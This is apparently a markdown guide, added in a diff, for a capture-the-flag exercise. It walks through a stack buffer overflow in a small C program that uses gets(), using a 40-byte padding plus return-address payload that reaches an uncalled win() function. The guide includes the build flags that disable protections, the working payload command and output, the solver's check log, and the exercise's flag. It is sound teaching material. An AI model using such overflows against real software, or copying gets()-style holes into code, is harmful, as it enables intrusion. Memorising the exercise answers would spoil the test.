@@ -1,0 +1,254 @@
+# P1: what happens when the input is longer than the space for it
+
+## What to do
+
+Make a program print a flag that nothing in it is supposed to print. You will
+not write a single instruction: the function that prints the flag is already
+compiled into the file. The job is to send the input that reaches it.
+
+Budget: about three seconds of machine time, no network, no downloads. You
+need `python3` and a C compiler (`gcc` on Linux, `cc` on a Mac; both are
+usually already installed). If there is no compiler, the check at the end
+skips itself instead of failing, and says so.
+
+## What you have
+
+- `pwn01/vuln.c` — the whole target, 26 lines. Read it before anything else;
+  every fact below is visible in it.
+- `pwn01/flag.txt` — the file `win()` prints. It is the prize, and it is not
+  hidden from you. Nothing about this exercise depends on you not knowing it.
+- `solvers/pwn01.py` — the attack, plus the two results that look like
+  failures and are not.
+- `verify.py` — runs the above and compares its output to this file,
+  character for character.
+- Nothing else. No debugger, no exploit framework, no shellcode.
+
+## In plain words
+
+A C function gets a patch of stack to work in. `getch()` in this file asks for
+32 bytes of it:
+
+```c
+char buf[32];
+gets(buf);
+```
+
+`gets()` copies a line of input into that space and does not ask how long the
+line is. There is no limit in the function signature and no check in the copy.
+Whatever you send goes in.
+
+Immediately after those 32 bytes, on the stack, sit two more 8-byte slots: the
+saved frame pointer, and the address the function will return to. If you send
+more than 32 bytes, the extra bytes land in those slots instead of being
+dropped.
+
+So the last eight bytes of your input are not text any more. They are the
+address the program will jump to next.
+
+```
+   lower addresses                                    higher addresses
+   +----------------------+------------------+---------------------------+
+   |  buf[32]             |  saved rbp       |  return address           |
+   |  gets() writes here  |  8 bytes         |  where getch() goes back  |
+   +----------------------+------------------+---------------------------+
+            32 bytes              8 bytes              8 bytes
+            'A' x 40 ----------------------------------'
+                                                      |
+                              win()'s address goes here, as 8 raw bytes
+
+   payload = 40 filler bytes + 8 bytes of address = 48 bytes total
+```
+
+Thirty-two plus eight is forty, so the return address starts at byte 40. That
+is the whole offset. You do not need a debugger to find it; you need to read
+the line `char buf[32];` and know that the frame pointer is one more 8-byte
+slot.
+
+## Steps
+
+### 1. Build the target
+
+```
+$ cd pwn01
+$ gcc -fno-stack-protector -no-pie -O0 -o vuln vuln.c
+vuln.c: In function 'getch':
+vuln.c:18:5: warning: implicit declaration of function 'gets'; did you mean 'fgets'?
+   18 |     gets(buf);
+      |     ^~~~
+      |     fgets
+/usr/bin/ld: vuln.c:(.text+0xbd): warning: the `gets' function is dangerous and should not be used.
+```
+
+The build works. The warnings are the point: the compiler itself is telling
+you where the hole is.
+
+Three of those arguments are guard rails being removed on purpose:
+
+- `-fno-stack-protector` — no canary value checking whether the buffer
+  overflowed.
+- `-no-pie` — the program loads at a fixed address, so `win()`'s address is
+  the same on every run.
+- `-O0` — no optimiser, so the stack layout matches the source.
+
+A normal program on a modern system keeps all three. This file is about the
+mechanism, not about a target you are allowed to point at someone.
+
+### 2. Confirm the function exists and is never called
+
+```
+$ grep -n "win" vuln.c
+4:void win(void) {
+```
+
+One hit, the definition. Nothing calls it. Now run the program normally:
+
+```
+$ echo hello | ./vuln
+say something:
+you said: hello
+bye
+```
+
+`win()` is in the binary and unreachable from the source. That gap is the
+target.
+
+### 3. The wrong move, measured: two results that look like answers
+
+Send exactly what fits, then send a little more:
+
+```
+$ python3 -c "import sys; sys.stdout.buffer.write(b'A'*32)" | ./vuln
+say something:
+you said: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+bye
+$ echo $?
+0
+```
+
+Clean exit, no flag. Fill the buffer exactly and nothing is overwritten; the
+program behaves. **"It did not crash" is not success.**
+
+```
+$ python3 -c "import sys; sys.stdout.buffer.write(b'A'*40)" | ./vuln
+say something:
+```
+
+Dead, no output after the prompt. On this machine:
+
+```
+$ echo $?
+132
+```
+
+132 is 128 + 4: the shell saying "killed by signal 4". Eight more bytes went
+somewhere that is not code, and the process died on the way. On many machines
+the same input gives a segfault (139) instead. Either way it is dead.
+
+**"It crashed" is not failure either.** Both of these are the wrong move, and
+both of them are what a person reports when they judge the result by the exit
+code instead of the output.
+
+### 4. The move
+
+Forty filler bytes put the 8-byte address exactly where the return goes.
+Rather than typing an address that belongs to my compiler, read it out of
+your own binary:
+
+```
+$ python3 -c "
+import sys,struct; sys.path.insert(0,'../solvers')
+from pwn01 import sym_addr
+w=sym_addr('./vuln','win')
+sys.stdout.buffer.write(b'A'*40+struct.pack('<Q',w))
+" | ./vuln
+say something:
+you said: AAAAAAAA<eight garbage characters>
+flag: pwn{one_line_overflow_to_a_function_that_already_exists}
+$ echo $?
+139
+```
+
+The flag is out, and the process is dead: 139 is a segfault. Read that
+carefully, because it is the trap in this exercise and the reason step 3
+exists. **A winning run can still exit on a signal.**
+
+The garbage after `you said:` is the address being printed as text by
+`printf("you said: %s\n", buf)`. It is not corruption and it is not a sign
+that the payload failed.
+
+`sym_addr` walks the ELF symbol table in about forty lines of Python. `nm`
+would do the same job; it is not used here only so that this file needs one
+dependency instead of two.
+
+### 5. Why it still dies after the flag
+
+`win()` was built to be called by a `call` instruction, not jumped into from a
+`ret`. It prints the flag, then returns… to whatever the next 8 bytes on the
+stack happen to be, which your payload never set. The flag is printed before
+that happens, so the program dies with the prize already on stdout.
+
+That is why the check at the end looks at the flag text, not at the exit code.
+A worker that reports "exit 139" without reading stdout throws away the only
+evidence that it worked.
+
+### 6. Run the check
+
+```
+$ cd ..
+$ python3 solvers/pwn01.py
+  built pwn01/vuln from pwn01/vuln.c, guard rails off, no PIE, no optimiser
+  getch sits at 0x401210, win at 0x401186, read from the ELF symbol table
+  (those two numbers are yours, not the case file's: they depend on the
+   compiler. That is why the program below never quotes them back.)
+  ok   the program never calls win on its own
+  false failure 1: 32 bytes in, exit 0, flag printed: False
+  ok   a clean exit proves nothing: no crash, no flag
+  false failure 2: 40 bytes in, killed by signal 4, flag printed: False
+  ok   a crash proves nothing either: no flag came out
+  payload: 40 bytes of padding + win's 8-byte address = 48 bytes
+  exploit: flag printed: True, exit -11
+  ok   win ran and printed the flag the source never offers
+  one byte short: 39 bytes of padding, exit -11, flag printed: False
+  ok   one byte short of the saved frame pointer is a crash, not a win
+  and one byte INTO win printed the flag anyway: True, exit 0
+  landing on the wrong instruction boundary worked by accident today.
+  That is the reason to compute the address and check the flag, not a
+  reason to trust that it worked.
+5 passed, 0 failed
+```
+
+That last block is not a boast, it is a warning about evidence. Jumping to
+`win()` one byte late still printed the flag on this build, because the byte
+after the function's first instruction happened to be a valid place to land.
+A check that only asks "did it work" would have recorded that as skill.
+
+Then the machine check, which compares the whole output against this file:
+
+```
+$ python3 verify.py "stack overflow"
+```
+
+## What this does not prove
+
+- **It does not work on a normal program.** A stack canary catches the
+  overwrite, PIE randomises the address, and both are on by default.
+- **It does not need shellcode.** The function was already in the binary.
+  This is the smallest version of the idea: you do not inject code, you
+  redirect it.
+- **It does not defeat ASLR.** Take away `-no-pie` and the address changes
+  every run, and this payload stops working. Getting past that needs an
+  information leak, which is a different exercise.
+- **40 is not a law.** It is 32 bytes of buffer plus one saved frame pointer
+  on this compiler at `-O0`. Change any of those and the number changes.
+
+## Reader log
+
+- No outside read yet. The one question asked of every reader: the first line
+  you stopped following.
+
+## Exercise
+
+Rebuild without `-no-pie` (`gcc -fno-stack-protector -O0 -o vuln vuln.c`) and
+run step 4 again. Write down the two things that break and what you would need
+in order to fix each one. The answer to the second is the whole reason
+exploitation has a second stage.
